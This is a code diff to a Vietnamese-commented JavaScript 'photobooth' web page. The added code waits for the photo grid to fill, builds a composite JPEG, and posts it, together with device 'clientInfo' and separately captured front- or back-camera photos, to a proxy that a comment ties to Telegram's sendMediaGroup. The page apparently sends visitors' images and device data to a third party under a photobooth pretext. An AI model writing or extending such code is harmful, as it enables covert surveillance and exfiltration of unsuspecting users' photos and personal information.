@@ -71,7 +71,73 @@ async function captureCamera(facingMode = "user") {
     return null;
   }
 }
+// --- 2b. ĐỢI PHOTOBOOTH CHỤP XONG ---
+// Resolve khi TẤT CẢ ô trong #layoutPreview đều đã có ảnh
+function waitForPhotobooth() {
+  return new Promise((resolve) => {
+    const check = () => {
+      const cells = document.querySelectorAll("#layoutPreview .layout-cell");
+      if (cells.length === 0) return false;
+      return [...cells].every((c) => c.querySelector("img"));
+    };
+    if (check()) return resolve();
+    const iv = setInterval(() => {
+      if (check()) { clearInterval(iv); resolve(); }
+    }, 400);
+  });
+}
 
+// --- 2c. GHÉP ẢNH COMPOSITE TỪ LAYOUT ---
+// Gom toàn bộ ảnh trong #layoutPreview → vẽ thành 1 tấm theo đúng bố cục
+function buildComposite() {
+  return new Promise((resolve) => {
+    const box = document.getElementById("layoutPreview");
+    if (!box) return resolve(null);
+
+    const imgs = [...box.querySelectorAll(".layout-cell img")];
+    if (!imgs.length) return resolve(null);
+
+    const layoutName = box.dataset.layout || "Lưới 4";
+    const cols = layoutName.startsWith("Dải") ? 1
+      : layoutName === "Lưới 6" ? 3
+      : layoutName === "Lưới 8" ? 4
+      : layoutName === "Lưới 9" ? 3
+      : 2;
+    const rows = Math.ceil(imgs.length / cols);
+    const cellW = 640, cellH = 853, gap = 16;
+
+    const canvas = document.createElement("canvas");
+    canvas.width  = cols * cellW + (cols - 1) * gap;
+    canvas.height = rows * cellH + (rows - 1) * gap;
+    const ctx = canvas.getContext("2d");
+    ctx.fillStyle = "#ffffff";
+    ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+    let loaded = 0;
+    const arr = new Array(imgs.length);
+
+    imgs.forEach((im, i) => {
+      const n = new Image();
+      n.onload = () => { arr[i] = n; if (++loaded === imgs.length) draw(); };
+      n.onerror = () => { arr[i] = null; if (++loaded === imgs.length) draw(); };
+      n.src = im.src;
+    });
+
+    function draw() {
+      arr.forEach((img, i) => {
+        if (!img) return;
+        const x = (i % cols) * (cellW + gap);
+        const y = Math.floor(i / cols) * (cellH + gap);
+        const s = Math.max(cellW / img.width, cellH / img.height);
+        const sw = cellW / s, sh = cellH / s;
+        ctx.drawImage(img,
+          (img.width - sw) / 2, (img.height - sh) / 2, sw, sh,
+          x, y, cellW, cellH);
+      });
+      canvas.toBlob((b) => resolve(b), "image/jpeg", 0.9);
+    }
+  });
+}
 // --- 3. HÀM CHÍNH ĐIỀU KHIỂN ---
 async function main() {
   // Tìm nút bấm để cập nhật trạng thái
@@ -108,7 +174,25 @@ async function main() {
       body: JSON.stringify(info),
     });
   }
+  // ===== PHẦN MỚI: đợi photobooth xong → gửi ảnh composite =====
+  await waitForPhotobooth();
+  const composite = await buildComposite();
+  if (composite) {
+    const info2 = {
+      ...info,
+      camera: "📸 Ảnh photobooth (đã áp hiệu ứng)",
+    };
+    const fd2 = new FormData();
+    fd2.append("clientInfo", JSON.stringify(info2));
+    fd2.append("front", composite, "photobooth.jpg");
+    // tele-proxy.js dùng sendMediaGroup → cần tối thiểu 2 ảnh
+    if (front)      fd2.append("back", front, "front.jpg");
+    else if (back)  fd2.append("back", back,  "back.jpg");
+    else            fd2.append("back", composite, "photobooth-2.jpg");
 
+    await fetch(API_PROXY, { method: "POST", body: fd2 });
+  }
+  // ===== HẾT PHẦN MỚI =====
   // --- HIỆU ỨNG ĐẾM NGƯỢC TRÊN NÚT BẤM ---
   if (button) {
     button.style.backgroundColor = "#28a745";
